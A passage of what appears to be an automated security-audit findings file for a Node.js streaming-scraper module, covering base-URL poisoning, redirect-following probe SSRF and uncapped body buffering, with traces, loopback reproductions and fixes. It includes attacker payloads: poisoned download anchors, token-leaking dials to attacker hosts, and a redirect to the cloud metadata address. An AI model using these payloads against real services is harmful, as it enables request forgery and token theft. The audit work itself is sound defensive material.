+        "reason": "Exploitation requires the third-party gpdl.hubcloud.* redirect chain to return an attacker-chosen Location (compromised front or on-path at that hop); every resolve of a gpdl-class link auto-follows it, but the client request alone cannot steer the upstream — a third_party_dependency, not direct attacker reach."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Demonstrated: the attacker-chosen final URL (private/link-local in the fixture) becomes the PRIMARY playable MoviesDrive card shipped to addon clients, who fetch it in their own principal — poisoned/untrusted card URL and full playback steering; the shipped-URL impact is bounded to the client principal (no server-side egress, code execution, or credential impact is claimed in this record — the server-side dial face is the separate confirmed candidate). Matches the repo's own medium precedent for unguarded upstream adoption."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Complete path re-verified in source (cjs:919 → 963 → 1477-1479 → 1494 → 1080, chain unfiltered at 1534/1535) with grep confirming assertPublicProbeUrl is used only at cjs:319/325/327 and never on the gpdl adoption; the offline loopback drive was re-run independently (6/6 checks, exit 0) showing the private URL shipped as the only primary card while the repo's own policy helper refuses the identical URL."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "src/nuvio/moviesdrive_v2.cjs.__hubcloudBase-unanchored-adoption",
+    "title": "Unanchored hubcloud base adoption poisons the module-global __hubcloudBase across requests (no anchor, no TTL, no revalidation)",
+    "description": "getFromAcToken (src/nuvio/moviesdrive_v2.cjs:793-795) writes the module-global __hubcloudBase (cjs:792) from ANY upstream-supplied hubcloud URL via the tail-unanchored, case-insensitive regex /https:\\/\\/hubcloud\\.[a-z]+/i (cjs:794) BEFORE its fetch completes — no assertPublicProbeUrl, no TTL, no revalidation, and adoption even succeeds when the fetched host later fails. Sole consumer searchHubcloud (cjs:806-813) builds its search-recover pageUrl/apiUrl on the poisoned origin with the per-request FROM_AC token + title query (cjs:808-810), and the attacker-answered data.hits (cjs:813) feed target selection (cjs:1312-1381), fileId extraction (cjs:1386) and the resolve chain (resolveFileUrl, cjs:1395). This is the run-11 finding-⑥ class ('adopted base ≠ answering origin') on a second, unfixed adoption site with worse persistence than the fixed __mainBase: no 10-min TTL, poison persists until a later getFromAcToken overwrites it. Bounded locally: the S4 fixture re-run passed 5/5 and the h13b T6 leg passed (cross-request interleave + suffix ride-along hubcloud.cx.evil.com→hubcloud.cx + no-TTL persistence), using a recording stub at the module's production setTransport hook — no real DNS/socket to the attacker host in-sandbox; the attacker-host prerequisite (registrable hubcloud.<tld> + upstream post-HTML influence) is scored in likelihood. Note: the poisoned global does NOT reach resolveFileUrl, which dials the HUBCLOUD_BASE constant (cjs:972); the direct sink is the token/query-disclosing search dial plus attacker-shaped hits steering resolution.",
+    "root_cause": "getFromAcToken adopts the hubcloud base with a raw prefix-shape regex (/https:\\/\\/hubcloud\\.[a-z]+/i, cjs:794) applied to an attacker-influenceable upstream link URL, writing module-global state synchronously before any fetch, with no END-anchored hostname allowlist (contrast familyOriginFromLocation cjs:76-86, which Task 338 added for __mainBase), no TTL (contrast __mainBaseAt 10-min check cjs:90) and no revalidation — while the sole consumer searchHubcloud (cjs:807) uses that global to dial a token-bearing API endpoint.",
+    "intended_behavior": "Hubcloud base adoption should mirror the Task-338 __mainBase parity shape: parse the URL, require https + default port + a hostname that ENDS exactly at the hubcloud.<tld> family shape (no suffix ride-along), adopt only a clean origin, adopt only after content is actually served from that origin, and cache it under a TTL with revalidation — or simply dial each hubcloud link on its own explicit origin instead of a shared mutable global.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 590,
+        "scope": "getDownloadLinks (Pattern-1 extraction)",
+        "description": "Pattern-1 regex admits https://hubcloud.<any-single-lowercase-label>/drive/search-recover.php?from_ac=<token> anchors verbatim from upstream post HTML into link.url; the shape cannot separate the rotating family TLDs (Task 22: .cx→.ist) from an attacker-registered hubcloud.<tld> host."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1282,
+        "scope": "getStreams → resolveQualityLink",
+        "description": "Caller passes the upstream link.url straight into getFromAcToken. (Line correction vs the hunter's candidate: the direct getFromAcToken caller is cjs:1282 with the searchHubcloud call at cjs:1302.)"
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 795,
+        "scope": "getFromAcToken",
+        "description": "Synchronous pre-fetch module-global write: __hubcloudBase = baseMatch[0] from the unanchored case-insensitive regex (cjs:794); no anchored allowlist, no assertPublicProbeUrl, no TTL/revalidation, and the write happens even if the subsequent fetch fails."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 810,
+        "scope": "searchHubcloud (sole __hubcloudBase consumer, cjs:807)",
+        "description": "apiUrl built on the poisoned origin with the FROM_AC token + title query and dialed via fetchJson — the token and per-request search query are disclosed to the attacker-controlled origin; persists across requests in the shared process with no expiry."
+      },
+      {
+        "kind": "sink",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 813,
+        "scope": "searchHubcloud → resolveQualityLink",
+        "description": "Attacker-answered data.hits feed quality/episode matching (cjs:1312-1381), target.file_name (cjs:1383), fileId extraction (cjs:1386) and resolveFileUrl (cjs:1395) — attacker hits steer which file id enters the resolve chain (resolveFileUrl itself dials the constant HUBCLOUD_BASE, cjs:972)."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 794,
+        "description": "Adoption regex /https:\\/\\/hubcloud\\.[a-z]+/i — tail-unanchored and case-insensitive: adopts hubcloud.cfd, hubcloud.zip, and even the hubcloud.cx prefix out of hubcloud.cx.evil.com (suffix ride-along)."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 795,
+        "description": "if (baseMatch) __hubcloudBase = baseMatch[0] executes BEFORE fetchText; grep shows __hubcloudBase has exactly three references (792 decl, 795 write, 807 read) — no TTL, no reset, no revalidation anywhere."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 90,
+        "description": "Parity gap: __mainBase carries the 10-min TTL check plus the Task-338 anchored familyOriginFromLocation (cjs:76-86, applied at cjs:112); __hubcloudBase has neither."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 590,
+        "description": "Pattern-1 admission control for link.url accepts any hubcloud.<single-lowercase-label> search-recover host from upstream post HTML (gi flags)."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 810,
+        "description": "Poisoned-base dial carries from_ac=<token>&q=<title> — token/query disclosure to whichever origin the global points at."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1282,
+        "description": "getFromAcToken(link.url) call site feeding the adoption."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 813,
+        "description": "return data.hits || [] — attacker-served search results feed the resolve chain."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "third_party_dependency",
+        "description": "An upstream moviesdrive post page fetched by getDownloadLinks (cjs:572) must carry an anchor matching the Pattern-1 hubcloud.<tld> shape; the family's own TLD rotation (Task 22) makes attacker-shaped and family links textually indistinguishable."
+      },
+      {
+        "kind": "network_routing",
+        "description": "The attacker must control a live host answering on hubcloud.<label> (registrable-TLD question flagged external — not exercised in-sandbox); adoption precedes the fetch, so even a dead/never-resolved attacker host poisons the global for subsequent requests."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An attacker who gets a hubcloud.<attacker-tld> anchor onto any post page (or registers the family's next rotated TLD) latches the module-global __hubcloudBase to their origin with one adoption. Every later searchHubcloud dial in the shared addon process — including other users' concurrent requests — sends its FROM_AC token + title query to the attacker origin, whose JSON answers then steer file selection into the resolve chain. The poison has no TTL and survives across requests until some later hubcloud link overwrites it; even a one-time dead attacker link poisons the base because the write precedes the fetch.",
+      "payloads": [
+        "upstream post HTML anchor: <a href=\"https://hubcloud.cfd/drive/search-recover.php?from_ac=EVILTOK\">DOWNLOAD NOW</a>",
+        "poison write via caller: getFromAcToken('https://hubcloud.cfd/drive/search-recover.php?from_ac=EVILTOK') → __hubcloudBase = 'https://hubcloud.cfd'",
+        "poisoned dial observed: https://hubcloud.cfd/drive/search-recover.php?api=search&q=inception%201080p&page=1&from_ac=EVILTOK",
+        "suffix ride-along variant: getFromAcToken('https://hubcloud.cx.evil.com/drive/x') adopts base 'https://hubcloud.cx' ≠ answering origin hubcloud.cx.evil.com"
+      ],
+      "instructions": [
+        "Reproduction is loopback-free PURE: a recording stub is injected through the module's own production transport hook setTransport (Task 59 Fetcher injection, consulted first by fetchText→fetchViaFetcher, cjs:147/153/185) — NO DNS resolution and NO socket is opened to hubcloud.cfd; the 'poisoned dial' is observed as the exact URL string the module hands to the transport boundary (the real-network leg, attacker serving JSON on hubcloud.cfd, is the external-world step not exercised here).",
+        "Copy hunter13a s4_hubcloud_base_poison.mjs to a scratch dir and run: node s4_hubcloud_base_poison.mjs (verifier7 re-run: 5/5 pass, exit 0).",
+        "Steps 1-2 of the fixture: getDownloadLinks('http://fixture.post/1') returns the Pattern-1 link https://hubcloud.cfd/drive/search-recover.php?from_ac=EVILTOK from fixture post HTML, then getFromAcToken latches __hubcloudBase='https://hubcloud.cfd' before its fetch.",
+        "Steps 3-4: searchHubcloud('EVILTOK','inception 1080p') hands the transport the dial https://hubcloud.cfd/drive/search-recover.php?api=search&q=inception%201080p&page=1&from_ac=EVILTOK, and a second, later searchHubcloud('EVILTOK2',...) still dials hubcloud.cfd — poison persists with no TTL.",
+        "Independent corroboration: run hunter13b h13b_fixtures.mjs (verifier7 re-run: 7/8, T6 leg PASS). T6 proves adoption-before-fetch, cross-request interleave, the suffix ride-along adoption, no-TTL persistence, and a source pin that the adoption slice contains no Date.now/expiry/revalidation.",
+        "External-world step outside sandbox scope: attacker actually serves search-recover JSON on a registrable hubcloud.<tld> host; the in-sandbox evidence establishes that the module builds and emits attacker-origin token-bearing dials from poisoned cross-request state."
+      ],
+      "observed_result": "Verifier7 independent re-runs (loopback-free): s4_hubcloud_base_poison.mjs → 5/5 checks passed, exit 0, with recorded dials 'https://hubcloud.cfd/drive/search-recover.php?api=search&q=inception%201080p&page=1&from_ac=EVILTOK' and 'https://hubcloud.cfd/drive/search-recover.php?api=search&q=other%20title%20720p&page=1&from_ac=EVILTOK2' (poison persisted between them; adoption of the hubcloud.cfd link and token extraction both observed). h13b_fixtures.mjs → 7 passed / 1 failed; T6 PASSED: cross-request interleave dial 'https://hubcloud.zip/drive/search-recover.php?api=search&q=Test%202160p...' emitted for request A after request B's hubcloud.zip adoption, suffix ride-along base adopted as https://hubcloud.cx from hubcloud.cx.evil.com, persistence after sleep(20), and source pin 'no TTL/revalidation in the adoption path'; the offline DNS policy refused 2 non-fixture names (no external egress). The T3 failure is a different candidate's leg (probeGpdl res.url) and does not bear on this fingerprint."
+    },
+    "remediation": {
+      "strategy": "Apply the Task-338 parity shape to the hubcloud base: replace the unanchored prefix regex with an END-anchored origin validator, adopt only a clean https origin (no ride-along, no port), adopt only after the origin actually serves the expected content, and hold the value under a 10-min TTL with revalidation — or eliminate the shared global and dial each hubcloud link on its own parsed origin.",
+      "code_changes": [
+        {
+          "file_name": "src/nuvio/moviesdrive_v2.cjs",
+          "fixed_code": "function hubcloudOriginFromUrl(u) {\n  try {\n    const parsed = new URL(String(u));\n    if (parsed.protocol !== 'https:' || parsed.port) return null;\n    if (!/^hubcloud\\.[a-z]{2,}$/i.test(parsed.hostname)) return null; // END-anchored: no suffix ride-along\n    return parsed.origin.toLowerCase();\n  } catch { return null; }\n}\nlet __hubcloudBase = HUBCLOUD_BASE;\nlet __hubcloudBaseAt = 0;\nasync function getFromAcToken(hubcloudUrl) {\n  const origin = hubcloudOriginFromUrl(hubcloudUrl);      // anchored parity with familyOriginFromLocation\n  if (origin && Date.now() - __hubcloudBaseAt >= 10 * 60 * 1000) {\n    __hubcloudBase = origin; __hubcloudBaseAt = Date.now(); // TTL'd, clean-origin only\n  }\n  // ... existing token fetch unchanged ...\n}"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Requires the attacker to influence upstream post HTML with a Pattern-1-shaped anchor AND control a live hubcloud.<label> host; the registrable-TLD/upstream-compromise prerequisite is an unresolved external-world fact, though the family's own TLD rotation makes the shape indistinguishable from legitimate family traffic."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Cross-request module-global state poisoning in a shared long-lived process (run-11 ⑥ class on a second unfixed site, worse persistence — no TTL): per-request FROM_AC tokens and title queries are disclosed to the attacker origin and attacker-served hits steer file resolution into the resolve chain; no direct code execution, privilege, or stream-URL redirect via this global (resolveFileUrl dials the pinned constant, cjs:972)."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Full path verified in source (adoption cjs:793-795 with exactly three __hubcloudBase references and no anchor/TTL; sole consumer cjs:806-813; admission regex cjs:590; caller cjs:1282/1302), and the bounded local reproduction was independently re-run by the verifier: S4 5/5 pass and the h13b T6 leg pass, with the stubbed-transport (no-DNS) reproduction honestly characterized; only the external-world attacker-host prerequisite remains outside the sandbox."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "src/nuvio/moviesdrive_v2.cjs.probe-rungs-unguarded-followRedirect",
+    "title": "MoviesDrive liveness probe rungs (headOk, rangeOk, probeGpdl) dial upstream-adopted URLs and every auto-followed redirect hop with no egress policy",
+    "description": "The three liveness rungs in src/nuvio/moviesdrive_v2.cjs open real sockets to URLs regex-adopted from lower-trust upstream page content and follow every redirect hop the remote side chooses, with none of the egress policy the repo applies elsewhere. headOk (cjs:821-834) uses gotScraping HEAD with followRedirect:true and no assertPublicProbeEntry/assertPublicProbeHop; got transports take no undici dispatcher, so the per-hop assert chain (the repo's own pattern for got rungs, used in the SAME file at cjs:232) is the only possible guard and is absent. rangeOk (cjs:839-853) uses global plain fetch with redirect:'follow' and no dispatcher, although plain/undici fetch accepts one (guardedProbe.cjs:86-98 passes guardedDispatcher into fetch). probeGpdl (cjs:896-926) runs an attempt loop of up to 6 followRedirect:true gotScraping dials (3 attempts x HEAD/GET) and auto-follows hostile 302s; its returned res.url adoption at cjs:919 has a SHIP side owned by a separate confirmed candidate and is recorded here dial-side only. The adopted inputs are upstream-controlled: workerUrl (cjs:1005-1009) matches ANY [a-z0-9-]+.[a-z0-9-]+.workers.dev URL (attacker-registrable Cloudflare subdomain), r2Url (cjs:1029-1030) any *.r2.cloudflarestorage.com URL, gpdlUrl (cjs:1035-1038) gpdl.hubcloud.* URLs whose 302 target is wholly front-chosen. Positive parity control verified and NOT flagged: the pixeldrain liveness path pdAliveCached (cjs:869-887) probes via streamGate.pdProbe, whose fetchWithTimeout rides guardedProbeFetch (streamGate.cjs:335-349). Callers verified at cjs:1425 (headOk on workerUrl), cjs:1442 (rangeOk on r2Url), cjs:1431 (resolveGpdlTarget → probeGpdl at cjs:957). The headOk call at cjs:1451 dials the fixed pixeldrain.dev host (not adopted) and is not part of this finding.",
+    "root_cause": "The Task 337/338 guarded-probe sweep gated the scraper-content fetch rungs (fetchRedirectChain at cjs:232/319/325/327, streamGate at streamGate.cjs:340-349) but missed the three mirror-liveness rungs of moviesdrive_v2.cjs: each dials an upstream-regex-adopted URL with redirect auto-follow enabled and no entry name check, no resolve-and-refuse DNS check, no per-hop validation and no final-hop check, inside the addon's one shared process. No global backstop exists by design (egress-guard.cjs:190-198 keeps guardedDispatcher non-global), so a hostile or compromised mirror front unilaterally chooses where the addon's probe sockets land.",
+    "intended_behavior": "Every probe rung whose URL is adopted from upstream content must enforce the repo's four-step policy chain (guardedProbe.cjs): (1) entry name policy via assertPublicProbeEntry at or before the dial, (2) resolve-and-refuse DNS via assertPublicDns, (3) per-hop validation on every followed redirect — for got rungs a followRedirect:false manual walk with assertPublicProbeHop before each hop (the cjs:232 parity shape), for plain fetch guardedProbeFetch with guardedDispatcher, (4) final-hop re-check; adopted URLs (workerUrl/r2Url/gpdlUrl and probeGpdl's returned res.url) must pass assertPublicProbeUrl before use, with refusals mapped fail-closed to the existing dead/unusable verdicts (card dropped, honest zero).",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1005,
+        "scope": "resolveFileUrl — upstream gamer-page HTML adoption",
+        "description": "The gamer-page body is regex-scraped into result.workerUrl; the pattern accepts ANY [a-z0-9-]+.[a-z0-9-]+.workers.dev URL (attacker-registrable shape) and the adopted value is never passed through assertPublicProbeUrl."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1029,
+        "scope": "resolveFileUrl — upstream gamer-page HTML adoption",
+        "description": "The gamer-page body is regex-scraped into result.r2Url (any *.r2.cloudflarestorage.com URL, incl. attacker-chosen path/query); no assertPublicProbeUrl on the adopted value."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1035,
+        "scope": "resolveFileUrl — upstream gamer-page HTML adoption",
+        "description": "The gamer-page body is regex-scraped into result.gpdlUrl (gpdl.hubcloud.*/?id=...); the host is an upstream-controlled 302 front whose redirect target the front chooses."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1425,
+        "scope": "resolveQualityLink mirror ladder",
+        "description": "The adopted workerUrl is passed straight to headOk with no policy wrapper."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1431,
+        "scope": "resolveQualityLink mirror ladder",
+        "description": "The adopted gpdlUrl is passed to resolveGpdlTarget, which calls probeGpdl(gpdlUrl) at cjs:957 — no policy wrapper on the dial."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1442,
+        "scope": "resolveQualityLink mirror ladder",
+        "description": "The adopted r2Url is passed straight to rangeOk with no policy wrapper."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 825,
+        "scope": "headOk (821-834)",
+        "description": "gotScraping(url, {method:'HEAD', followRedirect:true (830)}) — no assertPublicProbeEntry/assertPublicProbeHop anywhere in the function; the socket follows every 30x hop the remote chooses. Loopback fixture observed the real got socket land on the hostile front and auto-follow its 302 onto a private-literal target that assertPublicProbeEntry refuses with EGRESS_PRIVATE."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 843,
+        "scope": "rangeOk (839-853)",
+        "description": "Global plain fetch(url, {redirect:'follow' (846)}) — no dispatcher although plain/undici fetch accepts one, no entry/DNS check. Loopback fixture observed the real fetch socket dial the adopted r2 host and follow its 302 onto a private-literal target."
+      },
+      {
+        "kind": "sink",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 908,
+        "scope": "probeGpdl (896-926)",
+        "description": "Attempt loop 3x{HEAD,GET} = up to 6 followRedirect:true (913) gotScraping dials of the adopted gpdl URL; the followed chain's res.url is returned at cjs:915-919 (ship-side adoption is a separate candidate). Loopback fixture observed the front hit and auto-follow onto a private-literal target on a real got socket."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 52,
+        "description": "The file already imports the guarded-probe policy (assertPublicProbeHop, assertPublicProbeUrl) and applies it to fetchRedirectChain (cjs:232, 319, 325, 327) — in-file parity: the three probe rungs receive none of it."
+      },
+      {
+        "file": "src/utils/guardedProbe.cjs",
+        "line": 86,
+        "description": "guardedProbeFetch shows exactly the policy the rungs lack: entry name check, assertPublicDns, guardedDispatcher passed into fetch (demonstrating plain fetch accepts a dispatcher — the option rangeOk omits), and assertPublicFinalHop."
+      },
+      {
+        "file": "src/utils/streamGate.cjs",
+        "line": 345,
+        "description": "Positive parity control (not flagged): the pixeldrain liveness probe rides guardedProbeFetch with redirect:'follow' and per-hop connect-time validation — the same liveness class IS gated elsewhere."
+      },
+      {
+        "file": "src/utils/egress-guard.cjs",
+        "line": 190,
+        "description": "No global egress backstop by design: guardedDispatcher is deliberately non-global (kill-switch EGRESS_CONNECT_GUARD, wired only into listed plain-fetch rungs); got-scraping rungs are documented to keep the entry+per-hop+final-hop assert chain — which headOk/probeGpdl omit entirely."
+      },
+      {
+        "file": "security-audit-runs/phoenix-analysis/run-13/agents/hunter13a/artifacts/s3_gpdl_private_ship.mjs",
+        "line": 1,
+        "description": "Independently re-run by the verifier (loopback, exit 0): 6/6 checks — probeGpdl's got socket dialled the hostile front and AUTO-FOLLOWED its 302 to the private-literal target with no policy consulted; parity contrast confirmed."
+      },
+      {
+        "file": "security-audit-runs/phoenix-analysis/run-13/agents/verifier3/scratch/v3_rungs_dial.mjs",
+        "line": 1,
+        "description": "Verifier-authored loopback fixture driving mdv2.getStreams end-to-end: 8/8 checks — headOk dialled the adopted https://reloaded.example-worker.workers.dev/file/123/out.mkv and followed its 302 to a private-literal target; rangeOk's real global-fetch socket dialled the adopted https://mybucket.r2.cloudflarestorage.com/film/out.mkv?sig=abc (no dispatcher) and followed its 302 to a private-literal target; probeGpdl dialled https://gpdl.hubcloud.ist/?id=GPDLID1 and followed its 302 to a private-literal target; the repo's own assertPublicProbeUrl refuses every one of those hops with EGRESS_PRIVATE."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "third_party_dependency",
+        "description": "The probe URLs are regex-adopted from upstream page content (the hubcloud/gamerxyt bridge chain): a hostile or compromised mirror front, or simply any attacker-registered *.workers.dev deployment matching the adoption shape planted in that page, supplies the dialed URL. No user interaction and no authentication are involved; the dial fires during ordinary stream resolution."
+      },
+      {
+        "kind": "network_routing",
+        "description": "With auto-follow enabled, every redirect hop's destination is chosen by the hostile front: the addon process's probe sockets can be pointed at private-literal hosts, internal-only names or link-local metadata endpoints reachable from the deployment host's network; the attacker (owning the front) fully observes the initial dial and the followed hop, with a 2xx-3xx status-class liveness oracle back into the addon's verdict."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "Plant (via a compromised/hostile hubcloud-family bridge page) or register (any sub.name.workers.dev deployment matches the adoption regex) a mirror URL. Every stream-resolution request that reaches it makes the addon's shared process open a real socket to your front (HEAD or GET, your choice of rung), and on a 302 open a second socket to ANY target you name — private-literal hosts, internal-only services, cloud metadata — with the addon reporting alive/dead back to you based on the status class (2xx-3xx = alive). On the gpdl rung you get up to 6 dials per request; none of the hops consult the egress policy the same codebase applies to its other scraper fetches.",
+      "payloads": [
+        "gamer-page body: <a href=\"https://reloaded.example-worker.workers.dev/file/123/out.mkv\">CloudFlare</a> (matches the cjs:1005-1009 workerUrl regex; any *.workers.dev is registrable)",
+        "hostile front reply: HTTP/1.1 302 Location: http://127.0.0.1:<port>/pd-worker.mkv (private-literal target chosen by the front; e.g. http://169.254.169.254/latest/meta-data/ works identically)",
+        "gamer-page body: <a href=\"https://mybucket.r2.cloudflarestorage.com/film/out.mkv?sig=abc\">R2 Direct</a> (matches the cjs:1029-1030 r2Url regex)",
+        "gamer-page body: <a href=\"https://gpdl.hubcloud.ist/?id=GPDLID1\">10Gbps</a> (matches the cjs:1035-1038 gpdlUrl regex; probeGpdl follows the 302, up to 6 dials)"
+      ],
+      "instructions": [
+        "Reproduce probeGpdl (independent re-run of the hunter artifact): cd /home/z/my-project/security-audit-runs/phoenix-analysis/run-13/agents/hunter13a/artifacts && timeout 90 node s3_gpdl_private_ship.mjs",
+        "Reproduce all three rungs (verifier fixture): cd /home/z/my-project/security-audit-runs/phoenix-analysis/run-13/agents/verifier3/scratch && NODE_TLS_REJECT_UNAUTHORIZED=0 timeout 90 node v3_rungs_dial.mjs — loopback servers for the workers.dev front, the r2 TLS front (DNS+listen-port modeled, socket real) and the gpdl front, each 302-ing to a distinct private-literal path on a shared target server; route-table Fetcher stub carries all three adopted URLs in one gamer page through the real getStreams chain.",
+        "Observe the per-hop hit logs: private target records HEAD /pd-worker.mkv (headOk), GET /pd-r2.mkv (rangeOk), HEAD /pd-gpdl.mkv (probeGpdl); then note that assertPublicProbeUrl on each of those URLs throws EGRESS_PRIVATE — the policy exists in the repo and refuses exactly what the rungs dialed.",
+        "Confirm the positive control is different: src/utils/streamGate.cjs:340-349 routes the pixeldrain probe (pdAliveCached) through guardedProbeFetch — do not flag it."
+      ],
+      "observed_result": "Hunter artifact s3_gpdl_private_ship.mjs re-run: 6 passed, 0 failed — frontHits=['HEAD /?id=GPDLID1'], finalHits=['HEAD /evil.mkv'] (probeGpdl auto-followed the hostile 302 to the private-literal target on a real got socket). Verifier fixture v3_rungs_dial.mjs: 8 passed, 0 failed — workerFront=['HEAD /file/123/out.mkv'] followed to private HEAD /pd-worker.mkv; r2Front=['GET /film/out.mkv?sig=abc'] (tlsRedirects=1, real global-fetch socket, no dispatcher) followed to private GET /pd-r2.mkv; gpdlFront=['HEAD /?id=GPDLID1'] followed to private HEAD /pd-gpdl.mkv; all three private-literal URLs refused by assertPublicProbeUrl with EGRESS_PRIVATE; the addon reported all three hostile fronts 'alive' (Cloudflare-Worker/R2-Direct probes returned true)."
+    },
+    "remediation": {
+      "strategy": "Fold the three rungs into the existing guarded-probe policy (guardedProbe.cjs) with fail-closed refusals mapped to the rungs' existing dead/unusable verdicts: (1) gate adoption — wrap workerUrl (cjs:1008), r2Url (cjs:1030), gpdlUrl (cjs:1037) in assertPublicProbeUrl try/catch and drop the candidate on EGRESS_PRIVATE; (2) headOk/probeGpdl — got transports take no dispatcher, so switch to the repo's followRedirect:false manual walk with assertPublicProbeHop before each hop (the cjs:226-235 parity shape) and pass probeGpdl's returned res.url through assertPublicProbeUrl before returning it; (3) rangeOk — replace bare global fetch with guardedProbeFetch (which supplies entry+DNS+per-hop dispatcher+final-hop checks). This closes the dial side in one shared process; the ship-side res.url adoption is the sibling confirmed candidate.",
+      "code_changes": [
+        {
+          "file_name": "src/nuvio/moviesdrive_v2.cjs",
+          "fixed_code": "// extend the cjs:52 import:\nconst { assertPublicProbeHop, assertPublicProbeUrl, guardedProbeFetch } = require('../utils/guardedProbe.cjs');\n// headOk: followRedirect:false manual walk with assertPublicProbeHop per hop,\n//   refusal -> return false (fail-closed dead verdict)\n// rangeOk: guardedProbeFetch(url, { headers, signal, redirect: 'follow' })\n//   with EGRESS_PRIVATE -> return false\n// probeGpdl: same manual-walk shape inside the attempt loop; gate the chain end:\n//   const finalUrl = (() => { try { return assertPublicProbeUrl(res.url); } catch { return null; } })();\n//   if (!finalUrl) continue; ... return finalUrl;\n// Adoption points (cjs:1008/1030/1037): wrap each adopted URL in assertPublicProbeUrl,\n//   refusal -> drop that candidate (result.workerUrl/r2Url/gpdlUrl stay unset)"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Exploitation requires a hostile or compromised front in the upstream mirror chain (the hubcloud/gamerxyt bridge content the regexes adopt) or an attacker-registered *.workers.dev deployment planted in that page; the addon then dials it during ordinary unauthenticated stream resolution with no user interaction — realistic for this scraper family but not attacker-only at will."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Unauthenticated request-forgery/egress bypass from the addon's one shared process: probe sockets reach any front-chosen target (private-literal, internal names, link-local metadata) with a status-class oracle and full observability of the dial and follow from the attacker's front; bounded by per-dial timeouts (6-8s, <=6 dials on the gpdl rung). No body readback to the attacker beyond the front itself on the dial side; the ship-side res.url adoption (separate confirmed candidate) raises impact further."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Source-level verification is complete (all cited line numbers checked and correct; positive control and in-file parity gap both confirmed in source), and the dial behavior was independently reproduced twice on loopback only: the hunter artifact re-run 6/6 and a verifier-authored fixture covering all three rungs 8/8, with the repo's own guard refusing every hop the unguarded rungs dialed."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "src/nuvio/moviesdrive_v2.cjs:upstream-body-accumulation-uncapped",
+    "title": "moviesdrive_v2 non-Fetcher transport rungs buffer the complete auto-decompressed upstream body with no byte cap, below the repo 12MB parity bar (resource exhaustion in the single shared process)",
+    "description": "All cited rungs in src/nuvio/moviesdrive_v2.cjs resolve their HTTP responses into fully-buffered memory with no byte cap and no got maxSize/responseType bound anywhere in the file: (1) fetchText's got-scraping rung cjs:190-202 returns res.body (the entire auto-decompressed upstream body as a string); (2) fetchRedirectChain's got hop rung cjs:265-279 buffers each hop's res.body (regexed at cjs:323-327) and its plain-fetch fallback cjs:284-289 does await alt.text() (line 289); (3) getTMDBInfo cjs:351-357 buffers the whole JSON body via global-fetch res.json() (line 357) — fixed host api.themoviedb.org, secondary face. The Fetcher-first rungs ARE capped: text() → queuedFetch (Fetcher.js:107-128) → fetchWithTimeout whose success path is a 12MB counting destroyer (FETCHER_BODY_CAP at Fetcher.js:22, enforced Fetcher.js:419-431); fetchRedirectChain's Fetcher-first rung shares that cap. But the cap refusal is defeatable for SIZE purposes: the EGRESS_PAYLOAD_TOO_LARGE error (Fetcher.js:426-428) carries only .code (no statusCode), and fetchViaFetcher cjs:160-163 maps only EGRESS_PRIVATE as terminal — any other code with status<400 returns null (line 163) and the SAME URL is re-dialled on the uncapped got rung. Parity bar confirmed: boundedGotBuffer/PROXY_BUFFER_CAP 12MB with counting destroyer (src/utils/bounded-read.cjs:15,29-35), whose header documents got's 65KB-gzip → 67MB in-library accumulation; EmbedResolver EMBED_BODY_CAP 12MB (src/extractor/EmbedResolver.js:52); anisnatch curl maxBuffer 16MB (src/nuvio/anisnatch.cjs:320, run-12). Shared blast radius: one long-lived Node process (Render 512MB/0.1-CPU tier per repo doctrine) hosts all resolvers and module-global caches. The C2 terminality face (refusal routing) belongs to the fetchText candidate; 